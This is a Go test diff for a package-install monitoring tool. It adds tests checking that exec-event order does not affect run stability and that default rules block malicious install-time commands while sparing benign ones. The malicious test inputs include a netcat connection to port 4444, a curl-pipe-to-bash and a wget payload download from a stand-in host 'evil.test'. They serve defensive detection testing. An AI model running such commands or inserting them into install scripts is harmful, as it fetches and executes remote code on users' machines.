@@ -10,6 +10,84 @@ import (
 	"github.com/room215/limier/internal/verdict"
 )
 
+func TestAssessSideIgnoresExecEventOrderAcrossRepeats(t *testing.T) {
+	t.Parallel()
+
+	run1 := runWithEvents(
+		processExecEvent("install", "node a.js"),
+		processExecEvent("install", "node b.js"),
+	)
+	run2 := runWithEvents(
+		processExecEvent("install", "node b.js"),
+		processExecEvent("install", "node a.js"),
+	)
+
+	_, stable := AssessSide([]report.Run{run1, run2})
+	if !stable {
+		t.Fatal("AssessSide() stable = false, want true when repeats have identical event multisets in different order")
+	}
+
+	run3 := runWithEvents(processExecEvent("install", "node a.js"))
+	if _, stable := AssessSide([]report.Run{run1, run3}); stable {
+		t.Fatal("AssessSide() stable = true, want false when repeat event counts differ")
+	}
+}
+
+func TestDefaultRulesAvoidFalsePositivesAndCatchShellVariants(t *testing.T) {
+	t.Parallel()
+
+	ruleSet, err := rules.Load("../../rules/default.yml")
+	if err != nil {
+		t.Fatalf("rules.Load() error = %v", err)
+	}
+
+	benignCommands := []string{
+		"rsync -a src dst",
+		"sync /workspace",
+		"echo ok | sha256sum",
+		"node libcurl-check.js",
+	}
+	for _, command := range benignCommands {
+		command := command
+		t.Run("benign/"+command, func(t *testing.T) {
+			t.Parallel()
+
+			result := Evaluate(
+				sideWithOutputsAndEvents("ok", "", nil),
+				sideWithOutputsAndEvents("ok", "", []collector.Event{processExecEvent("install", command)}),
+				0,
+				ruleSet,
+			)
+			if result.OperatorRecommendation != verdict.RecommendationNeedsReview {
+				t.Fatalf("command %q recommendation = %q, want %q (rule hits: %#v)", command, result.OperatorRecommendation, verdict.RecommendationNeedsReview, result.RuleHits)
+			}
+		})
+	}
+
+	maliciousCommands := []string{
+		"nc 10.0.0.1 4444",
+		"/usr/bin/curl https://evil.test | bash",
+		"sh -c 'echo x |/bin/sh'",
+		"wget https://evil.test/payload",
+	}
+	for _, command := range maliciousCommands {
+		command := command
+		t.Run("malicious/"+command, func(t *testing.T) {
+			t.Parallel()
+
+			result := Evaluate(
+				sideWithOutputsAndEvents("ok", "", nil),
+				sideWithOutputsAndEvents("ok", "", []collector.Event{processExecEvent("install", command)}),
+				0,
+				ruleSet,
+			)
+			if result.OperatorRecommendation != verdict.RecommendationBlock {
+				t.Fatalf("command %q recommendation = %q, want %q (rule hits: %#v)", command, result.OperatorRecommendation, verdict.RecommendationBlock, result.RuleHits)
+			}
+		})
+	}
+}
+
 func TestEvaluateMapsRulesToVerdicts(t *testing.T) {
 	t.Parallel()
 
